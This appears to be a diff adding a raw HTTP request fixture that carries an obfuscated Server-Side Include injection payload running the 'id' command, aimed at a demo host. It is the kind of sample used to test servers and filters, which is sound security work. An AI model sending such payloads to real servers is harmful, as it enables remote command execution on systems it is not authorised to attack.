@@ -1,0 +1,4 @@
+GET /a?q=<!--%23/*%00*/exec%20cmd%3D"id"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
